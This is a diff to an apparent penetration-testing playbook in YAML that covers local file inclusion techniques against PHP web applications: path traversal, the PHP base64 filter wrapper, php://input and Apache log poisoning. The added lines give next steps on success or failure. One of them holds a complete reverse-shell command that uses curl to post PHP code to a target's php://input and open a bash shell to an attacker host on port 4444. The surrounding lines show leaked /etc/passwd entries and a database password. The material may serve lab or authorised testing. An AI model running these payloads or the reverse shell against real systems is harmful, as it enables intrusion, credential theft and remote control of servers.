@@ -29,6 +29,8 @@ techniques:
       - www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
     commonMistakes:
       - Not testing URL-encoded bypasses (`..%2f..%2f`) or double encoding (`%252e%252e%252f`).
+    ifSuccess: LFI confirmed! Read user accounts, source code, and configuration files.
+    ifFailure: Blocked or not vulnerable. Test PHP base64 filter wrapper.
     references:
       - https://github.com/swisskyrepo/PayloadsAllTheThings
       - https://portswigger.net/web-security
@@ -44,6 +46,8 @@ techniques:
       - '  $db_pass = "SuperSecretDBPassword!";'
     commonMistakes:
       - Including the `.php` extension in resource parameter if the application automatically appends `.php`.
+    ifSuccess: Source code recovered! Inspect for hardcoded database passwords, API keys, and admin credentials.
+    ifFailure: Filter wrapper blocked. Test Apache access log poisoning.
     references:
       - https://github.com/swisskyrepo/PayloadsAllTheThings
   - id: lfi-php-input
@@ -56,6 +60,8 @@ techniques:
       - uid=33(www-data) gid=33(www-data) groups=33(www-data)
     commonMistakes:
       - Requires `allow_url_include` to be enabled in `php.ini`.
+    ifSuccess: 'Direct RCE achieved! Spawn reverse shell: `curl -X POST --data "<?php system(''bash -i >& /dev/tcp/{{LHOST|10.10.14.2}}/4444 0>&1''); ?>" "{{TARGET_URL}}/index.php?page=php://input"`'
+    ifFailure: php://input refused. Test Apache/Nginx log poisoning.
     references:
       - https://github.com/swisskyrepo/PayloadsAllTheThings
   - id: lfi-apache-log-poison
@@ -68,5 +74,7 @@ techniques:
       - uid=33(www-data) gid=33(www-data) groups=33(www-data)
     commonMistakes:
       - Using browser URL bar to inject PHP code; browsers URL-encode `<` and `>`, breaking PHP execution. Use `nc` or `curl`.
+    ifSuccess: Log poisoned and command executed! Spawn reverse shell with parameter `&c=...`.
+    ifFailure: Log file not readable by www-data. Check SSH auth log `/var/log/auth.log` poisoning.
     references:
       - https://github.com/swisskyrepo/PayloadsAllTheThings
